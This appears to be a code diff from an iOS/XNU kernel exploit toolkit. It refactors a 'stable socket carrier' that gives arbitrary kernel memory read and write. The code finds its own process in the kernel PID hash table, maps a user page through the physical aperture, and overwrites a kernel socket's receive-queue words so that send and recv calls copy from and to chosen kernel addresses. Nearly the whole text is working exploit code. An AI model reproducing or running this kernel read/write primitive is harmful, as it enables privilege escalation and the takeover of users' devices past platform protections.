@@ -29,20 +29,12 @@ static const uint64_t kSocketReceiveFlagsOffset = 0xf0ULL;
 static const uint64_t kPIDLinkToProcOffset = 0xa0ULL;
 static const uint64_t kPIDLinkToPIDOffset = 0x40ULL;
 
-// Rebuild a canonical pointer while preserving the 42-bit allocation tag in
-// bits 59:56. The CPU checks that tag on kernel heap access.
-static uint64_t socket_access_pointer(uint64_t raw, uint32_t bits) {
-    return krw_access_pointer(raw, bits);
-}
-
 static BOOL socket_pointer_is_valid(uint64_t value, uint32_t bits) {
     const uint64_t canonical = krw_canonical_pointer(value, bits);
-    if (!canonical || canonical == UINT64_MAX) return NO;
-    const uint64_t tagMask = UINT64_C(0x0f00000000000000);
-    const uint64_t access = bits == 42 ? (canonical & ~tagMask) | (value & tagMask) : canonical;
-    if (value != access) return NO;
+    const uint64_t access = krw_access_pointer(value, bits);
     uint64_t top = canonical >> 32;
-    return bits == 39 ? top >= UINT64_C(0xffffff80) && top <= UINT64_C(0xfffffffe) : top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffffe);
+    BOOL inRange = bits == 39 ? top >= UINT64_C(0xffffff80) && top <= UINT64_C(0xfffffffe) : top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffffe);
+    return canonical && canonical != UINT64_MAX && value == access && inRange;
 }
 
 // A 42-bit physical-aperture address starts with 0xfffffd and has no heap tag.
@@ -52,7 +44,7 @@ static BOOL socket_is_aperture_pointer(uint64_t value, uint32_t bits) {
 }
 
 static uint64_t socket_mapping_pointer(uint64_t raw, uint32_t bits) {
-    return socket_is_aperture_pointer(raw, bits) ? raw : socket_access_pointer(raw, bits);
+    return socket_is_aperture_pointer(raw, bits) ? raw : krw_access_pointer(raw, bits);
 }
 
 static BOOL socket_mapping_pointer_is_valid(uint64_t value, uint32_t bits) {
@@ -106,8 +98,6 @@ typedef struct {
     uint64_t physicalStart;
     uint64_t virtualStart;
     uint64_t pageCount;
-    BOOL boundsLoaded;
-    BOOL virtualLoaded;
 } KRWPAPTRange;
 
 // Socket setup owns these app resources until the queue is either published
@@ -124,9 +114,7 @@ typedef struct {
     uint64_t savedQueue[6];
     uint64_t scratchAddress;
     uint64_t scratchBaseline;
-    BOOL scratchSaved;
     BOOL scratchNeedsRestore;
-    BOOL scratchRestored;
     unsigned setupWrites;
 } KRWSocketSetup;
 
@@ -149,16 +137,13 @@ static BOOL socket_open_resources(KRWSocketSetup* setup, KRWSocketFail fail) {
     socklen_t lowWaterSize = sizeof(lowWater);
     socklen_t highWaterSize = sizeof(highWater);
     int lowStatus = getsockopt(setup->fds[1], SOL_SOCKET, SO_RCVLOWAT, &lowWater, &lowWaterSize);
-    int lowErrno = errno;
     int highStatus = getsockopt(setup->fds[1], SOL_SOCKET, SO_RCVBUF, &highWater, &highWaterSize);
-    int highErrno = errno;
 
     // XNU initializes the receive memory limit to eight times its byte limit.
     const int wasteFactor = 8;
     if (lowStatus || highStatus || lowWaterSize != sizeof(lowWater) || highWaterSize != sizeof(highWater) || lowWater != 1 || highWater < 64 || highWater > 0x100000 ||
         highWater > INT32_MAX / wasteFactor) {
-        return fail([NSString
-            stringWithFormat:@"receive limits low=%d/%d errno=%d size=%u high=%d/%d errno=%d size=%u", lowStatus, lowWater, lowErrno, lowWaterSize, highStatus, highWater, highErrno, highWaterSize]);
+        return fail([NSString stringWithFormat:@"receive limits are invalid: low=%d high=%d", lowWater, highWater]);
     }
     setup->savedQueue[0] = (uint64_t)(uint32_t)highWater << 32;
     setup->savedQueue[1] = (uint64_t)(uint32_t)(highWater * wasteFactor) << 32;
@@ -184,7 +169,7 @@ static BOOL socket_find_self_process(const KRWKernelLayout* layout, uint64_t sli
     unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
     if (shift < 32 || shift > 63) return fail(@"process hash descriptor has an invalid shift");
     uint64_t mask = UINT64_MAX >> shift;
-    uint64_t hashTable = socket_access_pointer(descriptor, vaBits);
+    uint64_t hashTable = krw_access_pointer(descriptor, vaBits);
     uint64_t index = krw_pid_hash((uint32_t)getpid()) & mask;
     if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0 || !socket_pointer_is_valid(hashTable, vaBits) || (hashTable & 7) != 0 || index > mask) {
         return fail(@"process hash bucket is outside its guarded table");
@@ -193,7 +178,7 @@ static BOOL socket_find_self_process(const KRWKernelLayout* layout, uint64_t sli
     uint64_t rawLink = 0;
     if (!readWord(hashTable + index * sizeof(uint64_t), &rawLink, @"process hash bucket")) return NO;
     for (unsigned depth = 0; depth < 16 && rawLink; ++depth) {
-        uint64_t link = socket_access_pointer(rawLink, vaBits);
+        uint64_t link = krw_access_pointer(rawLink, vaBits);
         uint64_t pidWord = 0;
         if (!socket_pointer_is_valid(link, vaBits) || (link & 7) != 0 || link < kPIDLinkToProcOffset || !readWord(link - kPIDLinkToPIDOffset, &pidWord, @"process hash PID")) {
             break;
@@ -245,7 +230,6 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
 
     KRWPAPTRange ranges[64] = {0};
     KRWPAPTRange* rangeCache = ranges;
-    __block BOOL rangeCountKnown = NO;
     __block unsigned rangeCount = 0;
     NSInteger (^tryRange)(unsigned, uint64_t, uint64_t*) = ^NSInteger(unsigned rangeIndex, uint64_t physical, uint64_t* alias) {
       KRWPAPTRange* range = &rangeCache[rangeIndex];
@@ -256,7 +240,7 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
           fail(@"physical-aperture table entry is invalid");
           return -1;
       }
-      if (!range->boundsLoaded) {
+      if (!range->pageCount) {
           uint64_t countWord = 0;
           if (!readWord(entry, &range->physicalStart, @"physical-aperture range start") || !readWord(lastField, &countWord, @"physical-aperture page count")) return -1;
           if (countWord > UINT32_MAX) {
@@ -264,7 +248,6 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
               return -1;
           }
           range->pageCount = (uint32_t)countWord;
-          range->boundsLoaded = YES;
       }
 
       uint64_t span = 0;
@@ -276,7 +259,7 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
       }
       if (physical < range->physicalStart || physical >= physicalEnd) return 0;
 
-      if (!range->virtualLoaded) {
+      if (!range->virtualStart) {
           uint64_t rawVirtualStart = 0;
           if (!readWord(entry + 8, &rawVirtualStart, @"physical-aperture mapped start")) return -1;
           range->virtualStart = socket_mapping_pointer(rawVirtualStart, setup->vaBits);
@@ -284,7 +267,6 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
               fail(@"physical-aperture mapped start is invalid");
               return -1;
           }
-          range->virtualLoaded = YES;
       }
 
       uint64_t mapped = 0;
@@ -303,7 +285,7 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
       if (!physical || (physical & pageMask) != 0) return fail(@"physical-aperture target is not a 16 KiB page");
       NSInteger found = tryRange(0, physical, alias);
       if (found != 0) return found > 0;
-      if (!rangeCountKnown) {
+      if (!rangeCount) {
           uint64_t countPointer = 0;
           uint64_t countWord = 0;
           if (!readPointer(layout->socketApertureCountPointer + slide, &countPointer, @"physical-aperture range count") || !readWord(countPointer, &countWord, @"physical-aperture live range count")) {
@@ -311,7 +293,6 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
           }
           if (countWord == 0 || countWord > 64) return fail(@"physical-aperture range count is invalid");
           rangeCount = (unsigned)countWord;
-          rangeCountKnown = YES;
       }
       for (unsigned rangeIndex = 1; rangeIndex < rangeCount; ++rangeIndex) {
           found = tryRange(rangeIndex, physical, alias);
@@ -329,8 +310,7 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
         if (level < 2 && !mapPhysical(leaf & tableMask, &table)) return NO;
     }
 
-    uint64_t pagePhysical = leaf & tableMask;
-    if (!mapPhysical(pagePhysical, pageAlias)) return NO;
+    if (!mapPhysical(leaf & tableMask, pageAlias)) return NO;
     uint64_t observed = 0;
     if (!readWord(*pageAlias + kSocketMarkerOffset, &observed, @"shared-page marker")) return NO;
     return observed == kSocketOriginalMarker ? YES : fail(@"shared-page alias marker did not match");
@@ -365,9 +345,8 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 
     // ANE changes only the tail. The next send installs all six queue words.
     setup->setupWrites |= 1U << 4;
-    NSError* operationError = nil;
-    if (![context write64MaxAtAddress:setup->kernelSocket + kSocketReceiveTailOffset value:setup->pageAlias + kSocketMessageOffset error:&operationError]) {
-        return fail([NSString stringWithFormat:@"receive tail install failed: %@", operationError.localizedDescription ?: @"unknown"]);
+    if (![context write64MaxAtAddress:setup->kernelSocket + kSocketReceiveTailOffset value:setup->pageAlias + kSocketMessageOffset loadResult:NULL]) {
+        return fail([NSString stringWithFormat:@"receive tail install failed: %@", context.errorMessage]);
     }
 
     uint64_t installQueue[6];
@@ -408,7 +387,6 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     if (recv(setup->fds[1], &setup->scratchBaseline, sizeof(setup->scratchBaseline), MSG_PEEK | MSG_DONTWAIT) != sizeof(setup->scratchBaseline)) {
         return fail(@"socket carrier did not read kernel scratch");
     }
-    setup->scratchSaved = YES;
 
     uint64_t scratchChanged = setup->scratchBaseline ^ UINT64_C(0x0101010101010101);
     setup->scratchNeedsRestore = YES;
@@ -431,7 +409,6 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
         return fail(@"socket carrier kernel restore did not read back");
     }
     setup->scratchNeedsRestore = NO;
-    setup->scratchRestored = YES;
 
     // Public writes require a steady eight-byte receive count.
     socket_set_range(message, setup->kernelSocket + kSocketReceiveQueueOffset, 8, 0);
@@ -445,7 +422,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 }
 
 @interface KRWContext (SocketCarrierPrivate)
-- (BOOL)installStableSocketCarrierWithError:(NSError**)error;
+- (BOOL)installStableSocketCarrier;
 @end
 
 @implementation KRWContext (SocketCarrier)
@@ -462,19 +439,19 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     return _socket.active && _socket.aneStopped && !_socket.faulted && !_socket.queueRestored;
 }
 
-- (BOOL)openStableSocketCarrierWithError:(NSError**)error {
+- (BOOL)openStableSocketCarrier {
     if (_socket.active) {
         if (_socket.queueRestored) {
-            return [self fail:@"socket carrier cleanup is incomplete" code:89 error:error];
+            return [self fail:@"socket carrier cleanup is incomplete"];
         }
         return YES;
     }
-    return [self installStableSocketCarrierWithError:error];
+    return [self installStableSocketCarrier];
 }
 
-- (BOOL)installStableSocketCarrierWithError:(NSError**)error {
+- (BOOL)installStableSocketCarrier {
     if (!self.ready || !_target.aneSubtype || !_layout.socketPIDHashDescriptor || !_layout.socketApertureCountPointer || !_layout.socketApertureTablePointer || !_layout.socketDebug) {
-        return [self fail:@"socket carrier requires a verified derived layout" code:89 error:error];
+        return [self fail:@"socket carrier requires a verified derived layout"];
     }
 
     KRWSocketSetup setup = {
@@ -486,7 +463,6 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     BOOL queueRestored = NO;
     BOOL readSessionOpen = NO;
     __block NSString* failure = nil;
-    __block NSError* operationError = nil;
     __block NSUInteger reads = 0;
 
     KRWSocketFail fail = ^BOOL(NSString* message) {
@@ -495,8 +471,8 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     };
     KRWSocketReadWord readWord = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
       if (reads >= 256) return fail(@"socket carrier setup reached its 256-read limit");
-      if (![self readAtAddress:address output:value size:sizeof(*value) error:&operationError]) {
-          return fail([NSString stringWithFormat:@"%@ read failed: %@", label, operationError.localizedDescription ?: @"unknown"]);
+      if (![self readAtAddress:address output:value size:sizeof(*value)]) {
+          return fail([NSString stringWithFormat:@"%@ read failed: %@", label, self.errorMessage]);
       }
       ++reads;
       return YES;
@@ -504,7 +480,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     KRWSocketReadPointer readPointer = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
       uint64_t raw = 0;
       if (!readWord(address, &raw, label)) return NO;
-      *value = socket_access_pointer(raw, setup.vaBits);
+      *value = krw_access_pointer(raw, setup.vaBits);
       if (!socket_pointer_is_valid(*value, setup.vaBits)) {
           return fail([NSString stringWithFormat:@"%@ is not a kernel pointer: %@", label, krw_hex(raw)]);
       }
@@ -513,11 +489,10 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
 
     @try {
         do {
-            NSError* sessionError = nil;
-            BOOL sessionStarted = [self beginBulkReadSessionWithError:&sessionError];
+            BOOL sessionStarted = [self beginBulkReadSession];
             readSessionOpen = _bulk.active;
             if (!sessionStarted) {
-                fail([NSString stringWithFormat:@"socket setup read session failed: %@", sessionError.localizedDescription ?: @"unknown"]);
+                fail([NSString stringWithFormat:@"socket setup read session failed: %@", self.errorMessage]);
                 break;
             }
 
@@ -527,9 +502,8 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
             if (!socket_map_user_page(&_layout, self.slide, &setup, readWord, readPointer, &setup.pageAlias, fail)) break;
             if (!socket_find_kernel_socket(&_layout, self.slide, &setup, readWord, readPointer, fail)) break;
 
-            NSError* sessionEndError = nil;
-            if (![self endBulkReadSessionWithError:&sessionEndError]) {
-                fail([NSString stringWithFormat:@"socket setup read cleanup failed: %@", sessionEndError.localizedDescription ?: @"unknown"]);
+            if (![self endBulkReadSession]) {
+                fail([NSString stringWithFormat:@"socket setup read cleanup failed: %@", self.errorMessage]);
                 break;
             }
             readSessionOpen = NO;
@@ -538,25 +512,23 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
         } while (0);
     } @finally {
         if (readSessionOpen) {
-            NSError* sessionEndError = nil;
-            if (![self endBulkReadSessionWithError:&sessionEndError]) {
-                failure = [NSString stringWithFormat:@"%@; setup read cleanup failed: %@", failure ?: @"socket setup failed", sessionEndError.localizedDescription ?: @"unknown"];
+            if (![self endBulkReadSession]) {
+                failure = [NSString stringWithFormat:@"%@; setup read cleanup failed: %@", failure ?: @"socket setup failed", self.errorMessage];
             }
         }
 
-        if (setup.scratchNeedsRestore && setup.scratchSaved && setup.setupWrites == 0x3f && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
+        if (setup.scratchNeedsRestore && setup.setupWrites == 0x3f && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
             KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)setup.page + kSocketMessageOffset);
             socket_set_range(message, setup.scratchAddress, 8, 0);
             if (send(setup.fds[0], &setup.scratchBaseline, 8, MSG_DONTWAIT) == 8) {
                 socket_set_range(message, setup.scratchAddress, 8, 8);
                 uint64_t observedScratch = 0;
-                setup.scratchRestored = recv(setup.fds[1], &observedScratch, 8, MSG_PEEK | MSG_DONTWAIT) == 8 && observedScratch == setup.scratchBaseline;
-                setup.scratchNeedsRestore = !setup.scratchRestored;
+                setup.scratchNeedsRestore = recv(setup.fds[1], &observedScratch, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || observedScratch != setup.scratchBaseline;
             }
         }
         if (setup.scratchNeedsRestore) failure = failure ?: @"socket carrier scratch restore failed";
 
-        if (passed && setup.scratchRestored && !setup.scratchNeedsRestore) {
+        if (passed && !setup.scratchNeedsRestore) {
             _socket.page = setup.page;
             _socket.fds[0] = setup.fds[0];
             _socket.fds[1] = setup.fds[1];
@@ -574,12 +546,10 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
                 for (unsigned index = 0; index < 6; ++index) {
                     if (!(setup.setupWrites & (1U << index))) continue;
                     uint64_t address = setup.kernelSocket + kSocketReceiveQueueOffset + index * sizeof(uint64_t);
-                    NSError* repairError = nil;
-                    BOOL wrote = index >= 3 && setup.savedQueue[index] == 0 ? [self zero64AtAddress:address error:&repairError]
-                                                                            : [self write64ExactAtAddress:address value:setup.savedQueue[index] error:&repairError];
+                    BOOL wrote = index >= 3 && setup.savedQueue[index] == 0 ? [self zero64AtAddress:address loadResult:NULL] : [self write64ExactAtAddress:address value:setup.savedQueue[index]];
                     if (!wrote) {
                         repaired = NO;
-                        failure = [NSString stringWithFormat:@"socket carrier cleanup failed at field %u: %@", index, repairError.localizedDescription ?: @"unknown"];
+                        failure = [NSString stringWithFormat:@"socket carrier cleanup failed at field %u: %@", index, self.errorMessage];
                     }
                 }
                 queueRestored = repaired;
@@ -597,19 +567,19 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
         }
     }
 
-    if (!passed || !_socket.active || !setup.scratchRestored) {
-        return [self fail:failure ?: @"stable socket carrier setup failed" code:89 error:error];
+    if (!passed || !_socket.active) {
+        return [self fail:failure ?: @"stable socket carrier setup failed"];
     }
     return YES;
 }
 
-- (BOOL)socketCarrierReadAtAddress:(uint64_t)address output:(void*)output size:(size_t)size error:(NSError**)error {
+- (BOOL)socketCarrierReadAtAddress:(uint64_t)address output:(void*)output size:(size_t)size {
     if (!_socket.active || !_socket.aneStopped || _socket.faulted || _socket.queueRestored || !output || size == 0) {
-        return [self fail:@"stable socket read has no ready carrier" code:90 error:error];
+        return [self fail:@"stable socket read has no ready carrier"];
     }
     uint64_t end = 0;
     if (!krw_is_kernel_address(address) || __builtin_add_overflow(address, (uint64_t)size - 1, &end) || !krw_is_kernel_address(end)) {
-        return [self fail:@"stable socket read range is invalid" code:90 error:error];
+        return [self fail:@"stable socket read range is invalid"];
     }
     KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + kSocketMessageOffset);
     uint8_t* destination = output;
@@ -622,7 +592,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
         socket_set_range(message, cursor, (uint32_t)amount, (int32_t)amount);
         ssize_t copied = recv(_socket.fds[1], destination, amount, MSG_PEEK | MSG_DONTWAIT);
         if (copied != (ssize_t)amount) {
-            return [self fail:[NSString stringWithFormat:@"stable socket read copied %zd of %zu bytes at %@ errno=%d", copied, amount, krw_hex(cursor), errno] code:90 error:error];
+            return [self fail:[NSString stringWithFormat:@"stable socket read copied %zd of %zu bytes at %@ errno=%d", copied, amount, krw_hex(cursor), errno]];
         }
         cursor += amount;
         destination += amount;
@@ -631,9 +601,9 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     return YES;
 }
 
-- (BOOL)socketCarrierStoreChunkAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size error:(NSError**)error {
+- (BOOL)socketCarrierStoreChunkAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size {
     if (!_socket.active || !input || size == 0 || size > 8) {
-        return [self fail:@"stable socket store has an invalid chunk" code:91 error:error];
+        return [self fail:@"stable socket store has an invalid chunk"];
     }
     KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + kSocketMessageOffset);
     socket_set_range(message, address, (uint32_t)size, 0);
@@ -642,40 +612,34 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     socket_set_range(message, _socket.kernelSocket + kSocketReceiveQueueOffset, 8, 0);
     ssize_t normalized = send(_socket.fds[0], &_socket.savedQueue[0], 8, MSG_DONTWAIT);
     if (written != (ssize_t)size || normalized != 8) {
-        return [self fail:[NSString stringWithFormat:@"stable socket store copied %zd of %zu bytes, count reset %zd of 8 at %@ errno=%d", written, size, normalized, krw_hex(address), errno]
-                     code:91
-                    error:error];
+        return [self fail:[NSString stringWithFormat:@"stable socket store copied %zd of %zu bytes, count reset %zd of 8 at %@ errno=%d", written, size, normalized, krw_hex(address), errno]];
     }
     return YES;
 }
 
-- (BOOL)socketCarrierWriteAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size error:(NSError**)error {
+- (BOOL)socketCarrierWriteAtAddress:(uint64_t)address input:(const void*)input size:(size_t)size {
     if (!_socket.active || !_socket.aneStopped || _socket.faulted || _socket.queueRestored || !input || size != sizeof(uint64_t) || (address & 7)) {
-        return [self fail:@"stable socket write requires one aligned 64-bit word" code:92 error:error];
+        return [self fail:@"stable socket write requires one aligned 64-bit word"];
     }
     uint64_t baseline = 0;
-    if (![self socketCarrierReadAtAddress:address output:&baseline size:sizeof(baseline) error:error]) return NO;
-    NSError* operationError = nil;
+    if (![self socketCarrierReadAtAddress:address output:&baseline size:sizeof(baseline)]) return NO;
     uint64_t observed = 0, requested = 0;
     memcpy(&requested, input, sizeof(requested));
-    BOOL stored = [self socketCarrierStoreChunkAtAddress:address input:input size:size error:&operationError] &&
-                  [self socketCarrierReadAtAddress:address output:&observed size:size error:&operationError] && observed == requested;
+    BOOL stored = [self socketCarrierStoreChunkAtAddress:address input:input size:size] && [self socketCarrierReadAtAddress:address output:&observed size:size] && observed == requested;
     if (stored) return YES;
-    BOOL restored =
-        [self socketCarrierStoreChunkAtAddress:address input:&baseline size:size error:nil] && [self socketCarrierReadAtAddress:address output:&observed size:size error:nil] && observed == baseline;
+    NSString* operationError = self.errorMessage;
+    BOOL restored = [self socketCarrierStoreChunkAtAddress:address input:&baseline size:size] && [self socketCarrierReadAtAddress:address output:&observed size:size] && observed == baseline;
     if (!restored) _socket.faulted = YES;
-    return [self fail:[NSString stringWithFormat:@"stable socket write failed (%@); rollback=%@", operationError.localizedDescription ?: @"unknown", restored ? @"succeeded" : @"failed"]
-                 code:92
-                error:error];
+    return [self fail:[NSString stringWithFormat:@"stable socket write failed (%@); rollback=%@", operationError, restored ? @"succeeded" : @"failed"]];
 }
 
-- (BOOL)closeStableSocketCarrierWithError:(NSError**)error {
+- (BOOL)closeStableSocketCarrier {
     if (!_socket.active) return YES;
     // Restore all six queue words before closing the socket or app page.
     if (!_socket.queueRestored) {
         KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + kSocketMessageOffset);
         if (!socket_restore_queue(message, _socket.fds, _socket.kernelSocket, _socket.savedQueue, MSG_DONTWAIT)) {
-            return [self fail:@"stable socket queue restore send failed; carrier retained" code:93 error:error];
+            return [self fail:@"stable socket queue restore send failed; carrier retained"];
         }
         _socket.queueRestored = YES;
     }
@@ -686,7 +650,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
         socklen_t lowSize = sizeof(lowWater);
         if (getsockopt(_socket.fds[1], SOL_SOCKET, SO_RCVBUF, &highWater, &highSize) != 0 || getsockopt(_socket.fds[1], SOL_SOCKET, SO_RCVLOWAT, &lowWater, &lowSize) != 0 ||
             highSize != sizeof(highWater) || lowSize != sizeof(lowWater) || highWater != (int)(_socket.savedQueue[0] >> 32) || lowWater != (int)(_socket.savedQueue[2] >> 32)) {
-            return [self fail:@"stable socket receive limits did not restore; carrier retained" code:93 error:error];
+            return [self fail:@"stable socket receive limits did not restore; carrier retained"];
         }
     }
     // Keep failed releases recorded so a later deinit can retry them.
@@ -717,9 +681,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     }
     if (releaseErrors.count || retained) {
         return [self fail:[NSString stringWithFormat:@"stable socket release failed: %@; fds_closed=%u page_released=%d retained=%d", [releaseErrors componentsJoinedByString:@", "], closedCount,
-                                                     pageReleased, retained]
-                     code:93
-                    error:error];
+                                                     pageReleased, retained]];
     }
     return YES;
 }
